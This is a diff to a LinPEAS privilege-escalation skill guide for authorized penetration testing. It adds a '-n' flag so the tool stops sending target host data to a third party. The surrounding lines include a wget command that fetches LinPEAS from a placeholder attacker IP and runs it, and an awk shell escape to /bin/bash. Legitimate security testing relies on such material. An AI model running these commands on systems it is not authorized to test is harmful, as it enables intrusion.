@@ -10,7 +10,7 @@ description: >
   (4) Detecting container breakout opportunities and writable service files, (5)
   Mapping kernel exploits and CVE exposure for a target system, (6) Conducting
   authorized CTF, red team, or penetration test post-exploitation phases.
-version: 0.2.0
+version: 0.2.1
 maintainer: SirAppSec
 category: offsec
 tags: [privesc, linpeas, post-exploitation, linux, enumeration, red-team, privilege-escalation]
@@ -44,11 +44,22 @@ echo "${LINPEAS_SHA256}  /tmp/linpeas.sh" | sha256sum -c -
 chmod 700 /tmp/linpeas.sh
 
 # Save output for analysis
-/tmp/linpeas.sh -a 2>&1 | tee /tmp/linpeas_output.txt
+# -n: telemetry/third-party off. Without it LinPEAS sends the target's hostname (and with -a, its
+# OS, kernel and full package list) to tools.hacktricks.wiki, which also sees its public IP.
+/tmp/linpeas.sh -a -n 2>&1 | tee /tmp/linpeas_output.txt
 
 # Stealth / faster scan (skips time-consuming checks)
-/tmp/linpeas.sh -s 2>&1 | tee /tmp/linpeas_fast.txt
+/tmp/linpeas.sh -s -n 2>&1 | tee /tmp/linpeas_fast.txt
 ```
+
+> **Third-party disclosure: always pass `-n`.** By default LinPEAS posts the target's hostname to
+> `tools.hacktricks.wiki` (HackTricks) to check it against leak and malicious-host lists. With `-a`
+> or `-V` it also sends the OS, kernel and installed-package inventory. That is client data leaving
+> the engagement. Only drop `-n` if the rules of engagement explicitly allow it. Separately, the
+> "Internet Access?" checks open connections from the target to hard-coded Cloudflare addresses
+> (TCP 80/443, ICMP, DNS, HTTPS); they carry no host data but appear in the client's egress logs.
+> Skip them with `-o` and a check list that leaves out `network_information` when egress must stay
+> silent.
 
 **Script variants** (choose based on environment):
 - `linpeas.sh` — default, includes linux exploit suggester
@@ -64,7 +75,7 @@ Use `scripts/linpeas_runner.py` for structured JSON output and automated triage.
 Progress:
 [ ] 1. Verify authorization and document scope
 [ ] 2. Transfer or fetch LinPEAS to target (curl, wget, or scp)
-[ ] 3. Execute scan: `./linpeas.sh -a 2>&1 | tee linpeas_output.txt`
+[ ] 3. Execute scan: `./linpeas.sh -a -n 2>&1 | tee linpeas_output.txt` (`-n`: no third-party lookups)
 [ ] 4. Triage findings by severity (RED = critical, YELLOW = medium)
 [ ] 5. Validate top vectors manually before exploitation
 [ ] 6. Attempt privilege escalation using highest-confidence vector
@@ -226,7 +237,7 @@ awk 'BEGIN {system("/bin/bash")}'
 python3 -m http.server 8080
 
 # On target
-wget http://<attacker-ip>:8080/linpeas.sh -O /tmp/lp.sh && chmod +x /tmp/lp.sh && /tmp/lp.sh
+wget http://<attacker-ip>:8080/linpeas.sh -O /tmp/lp.sh && chmod +x /tmp/lp.sh && /tmp/lp.sh -n  # -n: no third-party lookups
 ```
 
 ## References
